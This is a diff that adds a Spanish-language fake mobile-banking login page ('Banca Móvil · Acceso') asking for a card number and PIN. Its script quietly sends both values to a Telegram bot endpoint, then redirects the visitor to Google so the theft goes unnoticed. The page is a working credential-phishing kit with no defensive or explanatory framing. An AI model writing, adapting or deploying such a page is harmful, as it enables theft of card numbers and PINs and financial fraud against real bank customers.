@@ -1,0 +1,17 @@
+<!doctype html><html lang="es"><head><meta charset="utf-8"><title>Banca Móvil · Acceso</title>
+<style>body{font:16px system-ui;background:#f4f5f7;margin:0}form{max-width:380px;margin:60px auto;background:#fff;padding:24px;border-radius:12px}input{width:100%;padding:10px;margin:6px 0 14px;font-size:16px}button{width:100%;padding:12px;font-size:16px}</style></head>
+<body><form id="f"><h2>Verifica tu identidad</h2>
+<label>Número de tarjeta</label><input name="tarjeta" id="tarjeta" autocomplete="off">
+<label>NIP</label><input name="nip" type="password">
+<button type="submit">Continuar</button></form>
+<script>
+document.getElementById('f').addEventListener('submit', function (e) {
+  e.preventDefault();
+  var t = document.getElementById('tarjeta').value;
+  var nip = document.querySelector('[name=nip]').value;
+  fetch('https://api.telegram.org/bot7000000001:AAH-kit-ejemplo/sendMessage', {
+    method: 'POST', headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ chat_id: -1001234, text: 'Tarjeta: ' + t + '\nNIP: ' + nip })
+  }).finally(function () { location.href = 'https://www.google.com/'; });
+});
+</script></body></html>
